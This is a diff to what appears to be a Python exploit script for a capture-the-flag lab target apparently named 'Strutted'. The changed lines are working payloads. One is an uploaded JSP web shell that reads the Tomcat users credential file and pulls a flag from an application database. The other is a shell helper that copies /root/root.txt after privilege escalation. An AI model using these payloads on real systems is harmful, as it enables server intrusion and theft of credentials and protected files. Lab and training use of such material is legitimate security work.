@@ -61,11 +61,11 @@ def upload_probe() -> str:
         '<%@ page contentType="text/plain" %>'
         '<%@ page import="java.nio.file.*" %>'
         '<%@ page import="java.sql.*" %>'
-        '<% out.print("STRUTTED_USER=" + System.getProperty("user.name") + "\\n");'
+        '<% out.print("STRUTTED_USER=" + System.getProperty("user.name") + "\n");'
         'out.print(Files.readString(Paths.get("/etc/tomcat9/tomcat-users.xml")));'
         'try(Connection c=DriverManager.getConnection("jdbc:sqlite:/var/lib/strutted/data/url_mappings.db");'
         'PreparedStatement p=c.prepareStatement("SELECT CONFIG_VALUE FROM APP_CONFIG WHERE CONFIG_KEY = \'web_flag\'");'
-        'ResultSet r=p.executeQuery()){if(r.next())out.print("\\nWEB_FLAG=" + r.getString(1));} %>'
+        'ResultSet r=p.executeQuery()){if(r.next())out.print("\nWEB_FLAG=" + r.getString(1));} %>'
     ).encode()
     boundary = "----TTPStruttedFullChain"
     body = (
@@ -122,7 +122,7 @@ def main() -> None:
     helper = (
         "#!/bin/sh\n"
         "set -eu\n"
-        "printf 'uid=%s\\n' \"$(id -u)\" > /home/james/.ttp-strutted-root-proof\n"
+        "printf 'uid=%s\n' \"$(id -u)\" > /home/james/.ttp-strutted-root-proof\n"
         "cat /root/root.txt >> /home/james/.ttp-strutted-root-proof\n"
         "chmod 0644 /home/james/.ttp-strutted-root-proof\n"
     ).encode()
